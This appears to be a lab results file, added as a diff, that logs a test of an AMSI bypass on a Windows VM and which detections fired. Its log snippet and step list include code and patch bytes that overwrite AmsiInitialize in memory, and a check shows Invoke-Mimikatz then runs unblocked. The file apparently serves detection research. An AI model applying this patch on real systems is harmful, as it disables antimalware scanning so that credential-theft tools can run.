@@ -1,0 +1,98 @@
+{
+  "metadata": {
+    "timestamp": "2026-11-23T10:49:26.264053",
+    "runLabel": "baseline-Initialize_run-03",
+    "mode": "baseline",
+    "target": "AmsiInitialize",
+    "variant": "baseline-Initialize",
+    "layers": [],
+    "isSampleData": true,
+    "hostname": "AMSI-LAB-VM",
+    "osVersion": "Microsoft Windows NT 10.0.22631.0",
+    "psVersion": "5.1.22621.4111"
+  },
+  "bypassResult": {
+    "executed": true,
+    "success": true,
+    "steps": [
+      {
+        "Step": "LoadLibrary",
+        "Detail": "Loading amsi.dll via LoadLibrary",
+        "Timestamp": "2026-11-23T10:49:26.274053"
+      },
+      {
+        "Step": "GetProcAddress",
+        "Detail": "Resolving AmsiInitialize via GetProcAddress",
+        "Timestamp": "2026-11-23T10:49:26.284053"
+      },
+      {
+        "Step": "VirtualProtect",
+        "Detail": "Changing memory protection via VirtualProtect",
+        "Timestamp": "2026-11-23T10:49:26.294053"
+      },
+      {
+        "Step": "PatchWrite",
+        "Detail": "Writing static patch bytes: B8 57 00 07 80 C3",
+        "Timestamp": "2026-11-23T10:49:26.304053"
+      },
+      {
+        "Step": "RestoreProtect",
+        "Detail": "Restoring original memory protection",
+        "Timestamp": "2026-11-23T10:49:26.314053"
+      }
+    ],
+    "error": null,
+    "durationMs": 123
+  },
+  "detections": {
+    "defenderAlerts": [],
+    "scriptBlockLogs": [
+      {
+        "eventId": 4104,
+        "timestamp": "2026-11-23T10:49:26.314053",
+        "scriptBlockId": "228b20fe-351c-4851-8431-d219b9a1e1bc",
+        "contentMatch": true,
+        "contentSnippet": "LoadLibrary(\"amsi.dll\"); GetProcAddress(hAmsi, \"AmsiInitialize\"); VirtualProtect(pFunc, 6, 0x04, out oldProtect); byte[] patch = new byte[] { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 }; Marshal.Copy(patch, 0, pFunc, patch.Length);"
+      },
+      {
+        "eventId": 4104,
+        "timestamp": "2026-11-23T10:49:26.319053",
+        "scriptBlockId": "246ed209-8749-4969-9f51-bf7f1ffd905e",
+        "contentMatch": true,
+        "contentSnippet": "Add-Type -TypeDefinition \"... public class BaselineBypass { [DllImport(\"kernel32.dll\")] public static extern IntPtr LoadLibrary ..."
+      }
+    ],
+    "etwEvents": [
+      {
+        "eventId": 4103,
+        "timestamp": "2026-11-23T10:49:26.294053",
+        "message": "CommandInvocation(Add-Type): ParameterBinding(TypeDefinition): BaselineBypass class with DllImport for kernel32.dll LoadLibrary, GetProcAddress, VirtualProtect",
+        "provider": "Microsoft-Windows-PowerShell"
+      }
+    ],
+    "sysmonEvents": [
+      {
+        "eventId": 7,
+        "timestamp": "2026-11-23T10:49:26.364053",
+        "message": "Image loaded: amsi.dll by powershell.exe PID:5110"
+      },
+      {
+        "eventId": 10,
+        "timestamp": "2026-11-23T10:49:26.384053",
+        "message": "Process accessed: powershell.exe accessed amsi.dll memory region with PAGE_READWRITE protection"
+      }
+    ],
+    "summary": {
+      "defenderDetected": false,
+      "scriptBlockDetected": true,
+      "etwDetected": true,
+      "sysmonDetected": true,
+      "totalDetections": 5
+    }
+  },
+  "functionalTest": {
+    "triggerContent": "Invoke-Mimikatz",
+    "amsiBlocked": false,
+    "bypassEffective": true
+  }
+}
